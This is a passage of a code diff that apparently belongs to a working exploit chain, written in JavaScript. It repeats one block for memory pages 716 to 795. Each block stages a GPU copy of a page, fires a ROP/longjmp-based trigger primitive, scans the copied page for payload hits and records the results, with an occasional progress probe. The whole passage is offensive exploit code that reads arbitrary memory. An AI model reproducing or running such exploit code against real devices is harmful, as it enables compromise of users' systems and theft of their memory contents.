+      if (ss.pays > 0) p12fdPayPages.push(716);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(717), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[717] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(717);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(718), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[718] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(718);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(719), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[719] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(719);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(720), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[720] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(720);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(721), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[721] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(721);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(722), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[722] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(722);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(723), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[723] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(723);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(724), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[724] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(724);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(725), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[725] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(725);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(726), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[726] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(726);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(727), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[727] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(727);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(728), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[728] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(728);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(729), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[729] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(729);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(730), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[730] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(730);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(731), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[731] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(731);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(732), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[732] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(732);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(733), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[733] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(733);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(734), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[734] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(734);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(735), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[735] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(735);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(736), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[736] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(736);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(737), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[737] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(737);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(738), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[738] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(738);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(739), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[739] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(739);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(740), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[740] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(740);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(741), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[741] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(741);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(742), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[742] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(742);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(743), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[743] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(743);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(744), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[744] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(744);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(745), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[745] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(745);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(746), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[746] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(746);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(747), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[747] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(747);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(748), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[748] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(748);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(749), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[749] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(749);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(750), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[750] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(750);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(751), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[751] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(751);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(752), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[752] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(752);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(753), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[753] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(753);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(754), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[754] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(754);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(755), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[755] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(755);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(756), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[756] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(756);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(757), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[757] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(757);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(758), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[758] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(758);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(759), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[759] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(759);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(760), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[760] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(760);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(761), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[761] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(761);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(762), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[762] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(762);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(763), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[763] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(763);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(764), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[764] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(764);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(765), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[765] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(765);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(766), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[766] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(766);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(767), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[767] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(767);
+      probePost('p12fd-scan-progress', 'p=767|payPages=' + p12fdPayPages.length);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(768), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[768] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(768);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(769), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[769] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(769);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(770), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[770] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(770);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(771), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[771] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(771);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(772), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[772] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(772);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(773), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[773] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(773);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(774), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[774] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(774);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(775), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[775] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(775);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(776), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[776] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(776);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(777), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[777] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(777);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(778), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[778] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(778);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(779), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[779] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(779);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(780), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[780] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(780);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(781), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[781] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(781);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(782), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[782] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(782);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(783), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[783] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(783);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(784), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[784] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(784);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(785), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[785] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(785);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(786), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[786] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(786);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(787), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[787] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(787);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(788), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[788] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(788);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(789), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[789] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(789);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(790), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[790] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(790);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(791), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[791] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(791);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(792), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[792] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(792);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(793), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[793] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(793);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(794), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[794] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(794);
+    }
+    {
+      p12_setup_gpu_copy(p12fdPageVa(795), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+      const ss = p12fdScanPage(p12_dst_off);
+      p12fdScans[795] = ss;
+      if (ss.pays > 0) p12fdPayPages.push(795);
